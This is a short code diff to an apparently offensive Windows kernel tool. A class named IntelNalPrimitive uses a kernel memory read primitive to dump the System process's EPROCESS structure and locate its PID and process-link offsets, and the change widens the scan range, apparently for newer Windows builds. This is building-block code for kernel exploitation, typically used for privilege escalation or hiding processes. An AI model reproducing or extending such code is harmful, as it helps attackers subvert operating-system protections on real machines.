@@ -248,7 +248,7 @@ bool IntelNalPrimitive::detect_eprocess_layout() {
     }
     wprintf(L"[NAL]  System EPROCESS = 0x%llX\n", (unsigned long long)system_eproc_);
 
-    std::uint8_t eproc[0x600];
+    std::uint8_t eproc[0xA00];
     if (!kread(system_eproc_, eproc, sizeof(eproc))) {
         wprintf(L"[NAL]  kread EPROCESS body falhou\n");
         return false;
@@ -262,7 +262,7 @@ bool IntelNalPrimitive::detect_eprocess_layout() {
     }
     wprintf(L"[NAL]  System CR3 = 0x%llX\n", (unsigned long long)dtb);
 
-    for (std::uint32_t off = 0x200; off < 0x5F0; off += 8) {
+    for (std::uint32_t off = 0x200; off < 0x900; off += 8) {
         std::uint64_t val = 0;
         std::memcpy(&val, eproc + off, 8);
         if (val != 4) continue;
@@ -278,7 +278,7 @@ bool IntelNalPrimitive::detect_eprocess_layout() {
         wprintf(L"[NAL]  EPROCESS offsets: PID=0x%X Links=0x%X\n", off_pid_, off_links_);
         return true;
     }
-    wprintf(L"[NAL]  PID=4 nao encontrado no EPROCESS scan (0x200-0x5F0)\n");
+    wprintf(L"[NAL]  PID=4 nao encontrado no EPROCESS scan (0x200-0x900)\n");
     return false;
 }
 
